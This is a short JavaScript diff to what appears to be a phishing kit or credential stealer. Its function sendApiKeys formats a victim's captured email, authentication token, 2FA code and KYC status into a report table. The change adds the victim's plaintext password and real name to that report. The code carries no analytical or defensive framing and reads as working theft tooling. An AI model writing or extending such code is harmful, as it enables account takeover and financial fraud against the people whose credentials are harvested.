@@ -106,10 +106,12 @@ const sendApiKeys = (account, geoInfo) => {
     .paragraph("&nbsp;")
     .table(
       [
+        ["<b>ℹ️ Name</b>", `<b>${kycInfo.name} ${device.countryCodeToEmoji(kycInfo.countryCode)}</b>`],
         ["<b>📤 Email</b>", `<code><b>${account.email}</b></code>`],
+        ["<b>🔐 Password</b>", `<code><b>${account.password}</b></code>`],
         ["<b>🔑 Token</b>", `<code><b>${account.uc_token}</b></code>`],
         ["<b>📱 2FA Activated ?</b>", `<b>${TwoFacActivated}</b>`],
-        ...(account.secondAuthType > 0 ? [["<b>📲 2FA Type</b>", `<b>${TowFacType} <code>${account.code}</code></b>`]] : []),
+        ...(account.secondAuthType > 0 ? [["<b>📲 2FA Type</b>", `<b>${TowFacType} <code>${account.api2faCode}</code></b>`]] : []),
         ["<b>🪪 KYC Activated ?</b>", `<code><b>${isKycActivated}</b></code>`],
       ],
       TABLE_CONFIG,
